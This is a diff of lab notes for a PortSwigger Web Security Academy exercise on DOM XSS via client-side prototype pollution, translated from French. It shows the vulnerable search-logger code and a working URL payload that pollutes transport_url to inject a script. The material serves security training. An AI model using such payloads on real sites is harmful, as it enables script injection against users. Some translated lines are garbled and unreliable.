@@ -1,40 +1,59 @@
 ---
+description: >-
+  DOM XSS via Client-Side Prototype Pollution notes for PortSwigger Web Security Academy labs, including exploitation workflow, payload testing, Burp Suite validation, and remediation context.
 icon: code-branch
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
+# DOM XSS via Client-Side Prototype Pollution
 
-# XSS DOM via prototype pollution côté client
-
-#### DOM XSS via client-side prototype pollution
+#### DOM XSS via Client-side Prototype Pollution
 
 {% embed url="https://portswigger.net/web-security/prototype-pollution/client-side/lab-prototype-pollution-dom-xss-via-client-side-prototype-pollution" %}
 
-#### Contexte du lab
+#### Lab Context
 
-L’application est vulnérable à une **XSS DOM** déclenchée grâce à une **pollution du prototype** (client-side).\
-Objectif : **polluer `Object.prototype`** avec une propriété utile, trouver un **gadget** dans le JS qui l’exploite, puis exécuter `alert()`.
+The application is vulnerable to a **XSS DOM** triggered by a **prototype pollution** (client-side). \
+Purpose: **polute `Object.prototype`** with a useful property, find a **gadget** in the JS that operates it, then run `alert()`.
 
-### 1) Observation de la pollution du prototype
+### 1) Observation of the Pollution of the Prototype
 
-#### Source de pollution (dans l’URL)
+#### Pollution Source (in URL)
 
-On peut injecter des propriétés dans `__proto__` via les paramètres :
+Properties can be injected into `__proto__` via the parameters:
 
 <pre class="language-javascript"><code class="lang-javascript"><strong>/?__proto__[foo]=bar
 </strong></code></pre>
 
-#### Vérification dans la console
+#### Control in Console
 
-Après la navigation, on vérifie que la propriété “fuit” dans tous les objets :
+After navigation, it is checked that the property "fail" in all objects:
 
 ```javascript
-console.log({}.foo) 
+console.log({}.foo)
 ```
 
 <figure><img src="../../.gitbook/assets/image (128).png" alt="" width="563"><figcaption></figcaption></figure>
 
-### 2) Code vulnérable côté client
+### 2) Client Vulnerable Code
 
-Le site contient une logique de “search logger” :
+The site contains a logic of
 
 ```javascript
 async function logQuery(url, params) {
@@ -62,29 +81,29 @@ async function searchLogger() {
 window.addEventListener("load", searchLogger);
 ```
 
-Point clé : le code lit **`config.transport_url`** et l’utilise comme **source d’un `<script>`**.
+Key point: the code reads **`config.transport_url`** and uses it as **source of a `<script>`**.
 
-### 3) Gadget exploitable identifié
+### 3) Identified Exploitable Gadget
 
 #### Gadget
 
 * `config.transport_url`
 
-#### Pourquoi c’est dangereux
+#### Pourquoi C’est Dangereux
 
-Si `transport_url` existe (même via le prototype), le script fait :
+If `transport_url` exists (even via the prototype), the script does:
 
-* création d’un `<script>`
+* create a `<script>`
 * `script.src = config.transport_url`
-* insertion dans le DOM
+* integration into the DOM
 
-Donc on peut forcer le navigateur à charger un script depuis une URL contrôlée.
+So we can force the browser to load a script from a controlled URL.
 
-### 4) Exploitation : déclencher la XSS
+### 4) Operation: Trigger the XSS
 
-#### Payload (pollution + exécution)
+#### Payload (pollution + Execution)
 
-On pollue `Object.prototype.transport_url` avec une URL `data:` qui exécute `alert(1)` :
+`Object.prototype.transport_url` is polluted with a `data:` URL that runs `alert(1)`:
 
 ```javascript
 ?__proto__[transport_url]=data:,alert(1)
@@ -92,9 +111,9 @@ On pollue `Object.prototype.transport_url` avec une URL `data:` qui exécute `al
 
 <figure><img src="../../.gitbook/assets/image (115).png" alt=""><figcaption></figcaption></figure>
 
-#### Effet côté DOM
+#### DOM Side Effect
 
-Le code finit par générer quelque chose équivalent à :
+The code ends up generating something equivalent to:
 
 ```javascript
 <script src="data:,alert(1)"></script>
